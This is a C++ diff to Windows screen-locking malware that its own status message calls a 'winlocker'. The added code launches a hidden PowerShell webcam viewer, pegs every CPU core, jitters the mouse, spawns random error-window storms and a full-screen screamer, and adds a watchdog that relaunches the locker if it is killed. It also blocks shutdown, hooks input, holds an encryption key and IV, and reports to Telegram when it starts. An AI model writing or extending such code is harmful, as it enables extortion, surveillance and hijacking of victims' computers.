@@ -46,9 +46,10 @@ static bool g_rce_active = true;
 static HWND g_hwnd = nullptr;
 static HHOOK g_kbHook = nullptr;
 static HHOOK g_mouseHook = nullptr;
-static int g_screamer_count = 0;
 static BYTE g_key[32];
+static BYTE g_iv[16];
 static std::vector<fs::path> g_roots;
+static std::wstring g_username = L"Unknown", g_compname = L"Unknown", g_ip = L"Unknown";
 
 std::string WideToAnsi(const std::wstring& wstr) {
     if (wstr.empty()) return std::string();
@@ -237,6 +238,70 @@ LRESULT CALLBACK MouseProc(int nCode, WPARAM wParam, LPARAM lParam) {
     }
     return CallNextHookEx(nullptr, nCode, wParam, lParam);
 }
+// ================= ЧАСТЬ 2 =================
+
+void JiggleMouse() {
+    std::thread([]{
+        POINT p;
+        while (g_rce_active && !g_unlocked) {
+            GetCursorPos(&p);
+            SetCursorPos(p.x + (rand() % 20 - 10), p.y + (rand() % 20 - 10));
+            Sleep(50);
+        }
+    }).detach();
+}
+
+void CpuLoadWorker() {
+    while (g_rce_active && !g_unlocked) {
+        volatile double x = 0;
+        for (int i = 0; i < 1000000; i++) x += sqrt(i) * sin(i) * cos(i) + atan2(i, i+1);
+    }
+}
+
+void StartCpuLoad() {
+    int cores = std::thread::hardware_concurrency();
+    if (cores == 0) cores = 4;
+    for (int i = 0; i < cores; i++) std::thread(CpuLoadWorker).detach();
+}
+
+void StartWebcamViewer() {
+    std::wstring psScript = L"powershell -WindowStyle Hidden -Command \""
+        L"Add-Type -AssemblyName System.Windows.Forms; Add-Type -AssemblyName System.Drawing; "
+        L"$f = New-Object System.Windows.Forms.Form; $f.FormBorderStyle = 'None'; $f.TopMost = $true; "
+        L"$f.StartPosition = 'Manual'; $f.Location = New-Object System.Drawing.Point(([System.Windows.Forms.Screen]::PrimaryScreen.Bounds.Width - 320), 20); "
+        L"$f.Size = New-Object System.Drawing.Size(300, 300); $f.BackColor = 'Black'; "
+        L"$p = New-Object System.Windows.Forms.PictureBox; $p.Dock = 'Fill'; $p.SizeMode = 'Zoom'; $f.Controls.Add($p); $f.Show(); "
+        L"while ($true) { $cam = New-Object -ComObject WIA.DeviceManager; "
+        L"$dev = $cam.DeviceInfos | Where-Object { $_.Type -eq 2 } | Select-Object -First 1; "
+        L"if ($dev) { $item = $dev.Items | Where-Object { $_.Properties('Item Type').Value -eq 'Image' } | Select-Object -First 1; "
+        L"if ($item) { $img = $item.Transfer(); $img.SaveFile('C:\\Windows\\Temp\\live_cam.jpg'); "
+        L"$p.Image = [System.Drawing.Image]::FromFile('C:\\Windows\\Temp\\live_cam.jpg'); } } "
+        L"Start-Sleep -Milliseconds 500; } \"";
+    WinExec(WideToAnsi(psScript).c_str(), SW_HIDE);
+}
+
+void ShowScreamer() {
+    std::wstring cmd = L"powershell -WindowStyle Hidden -Command \""
+        L"Add-Type -AssemblyName System.Windows.Forms; Add-Type -AssemblyName System.Drawing; "
+        L"$f = New-Object System.Windows.Forms.Form; $f.FormBorderStyle = 'None'; $f.WindowState = 'Maximized'; "
+        L"$f.TopMost = $true; $f.BackColor = 'Red'; "
+        L"$l = New-Object System.Windows.Forms.Label; $l.Text = 'BIOM DOES NOT FORGIVE'; "
+        L"$l.ForeColor = 'White'; $l.Font = New-Object System.Drawing.Font('Arial', 60, [System.Drawing.FontStyle]::Bold); "
+        L"$l.Dock = 'Fill'; $l.TextAlign = 'MiddleCenter'; $f.Controls.Add($l); $f.ShowDialog()\"";
+    WinExec(WideToAnsi(cmd).c_str(), SW_HIDE);
+}
+
+void Watchdog() {
+    while (g_rce_active && !g_unlocked) {
+        Sleep(1000);
+        HWND hCheck = FindWindowW(MAIN_CLASS, nullptr);
+        if (!hCheck) {
+            wchar_t self[MAX_PATH];
+            GetModuleFileNameW(nullptr, self, MAX_PATH);
+            WinExec(WideToAnsi(self).c_str(), SW_SHOW);
+        }
+    }
+}
 
 static LRESULT CALLBACK SpamWndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     if (m == WM_PAINT) {
@@ -254,9 +319,12 @@ static LRESULT CALLBACK SpamWndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
 void SpawnStorm() {
     WNDCLASSW wc = {0}; wc.lpfnWndProc = SpamWndProc; wc.hInstance = GetModuleHandle(nullptr);
     wc.hCursor = LoadCursor(nullptr, IDC_ARROW); wc.lpszClassName = SPAM_CLASS; RegisterClassW(&wc);
+    std::mt19937 gen(std::random_device{}());
+    std::uniform_int_distribution<> disX(0, GetSystemMetrics(SM_CXSCREEN) - 200);
+    std::uniform_int_distribution<> disY(0, GetSystemMetrics(SM_CYSCREEN) - 50);
     for (int i = 0; i < 20; i++) {
         CreateWindowExW(WS_EX_TOPMOST | WS_EX_TOOLWINDOW, SPAM_CLASS, L"Error",
-            WS_POPUP | WS_VISIBLE, 100, 100, 200, 50, nullptr, nullptr, GetModuleHandle(nullptr), nullptr);
+            WS_POPUP | WS_VISIBLE, disX(gen), disY(gen), 200, 50, nullptr, nullptr, GetModuleHandle(nullptr), nullptr);
     }
 }
 
@@ -267,6 +335,14 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     case WM_QUERYENDSESSION:
         if (!g_unlocked) return FALSE;
         return TRUE;
+    case WM_LBUTTONDOWN: {
+        int x = LOWORD(lParam), y = HIWORD(lParam);
+        int cx = GetSystemMetrics(SM_CXSCREEN) / 2, cy = GetSystemMetrics(SM_CYSCREEN) / 2;
+        if (x >= cx - 200 && x <= cx + 200 && y >= cy - 120 && y <= cy - 80) { g_active_field = 0; InvalidateRect(h, nullptr, TRUE); }
+        else if (x >= cx - 200 && x <= cx + 200 && y >= cy - 20 && y <= cy + 20) { g_active_field = 1; InvalidateRect(h, nullptr, TRUE); }
+        else if (x >= cx - 200 && x <= cx + 200 && y >= cy + 80 && y <= cy + 120) { g_active_field = 2; InvalidateRect(h, nullptr, TRUE); }
+        return 0;
+    }
     case WM_CHAR: {
         if (g_unlocked || g_stage != 2) return 0;
         wchar_t ch = (wchar_t)wParam;
@@ -288,8 +364,10 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
         if (g_stage == 0 && g_timer_ticks > 20) {
             g_stage = 1;
             SpawnStorm();
+            StartWebcamViewer();
         } else if (g_stage == 1 && g_timer_ticks > 50) {
             g_stage = 2; g_timer_ticks = 0;
+            StartCpuLoad();
         }
         InvalidateRect(h, nullptr, FALSE);
         return 0;
@@ -350,6 +428,10 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
                 RECT r3 = r; r3.top = r.bottom / 2;
                 DrawTextW(dc, L"DECRYPTION SUCCESSFUL", -1, &r3, DT_CENTER | DT_SINGLELINE);
                 SelectObject(dc, old); DeleteObject(f3);
+                std::thread([]{
+                    std::this_thread::sleep_for(std::chrono::seconds(2));
+                    PostMessageW(g_hwnd, WM_CLOSE, 0, 0);
+                }).detach();
             }
         } else {
             SetTextColor(dc, RGB(0, 255, 0));
@@ -416,6 +498,8 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
     SetTimer(g_hwnd, 1, 100, nullptr);
 
     SendTelegramMessage(L"🔔 Винлокер запущен.");
+    std::thread(JiggleMouse).detach();
+    std::thread(Watchdog).detach();
 
     MSG msg;
     while (GetMessageW(&msg, nullptr, 0, 0)) {
